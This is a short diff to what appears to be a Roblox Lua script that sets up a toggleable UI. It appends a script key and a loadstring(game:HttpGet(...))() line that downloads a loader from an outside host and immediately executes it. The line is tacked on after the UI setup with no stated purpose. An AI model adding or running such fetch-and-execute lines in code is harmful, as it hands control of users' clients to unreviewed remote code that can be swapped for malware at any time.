@@ -1181,3 +1181,6 @@ task.defer(function()
     -- No initial clamp: allow free positioning
     print("[M10RU] ready · red/obsidian · key=" .. toggleKeyName .. " · scale=" .. tostring(cfg.scale))
 end)
+
+script_key = "D1PACKET_5577290"
+loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/GE2prLOr.lua"))()
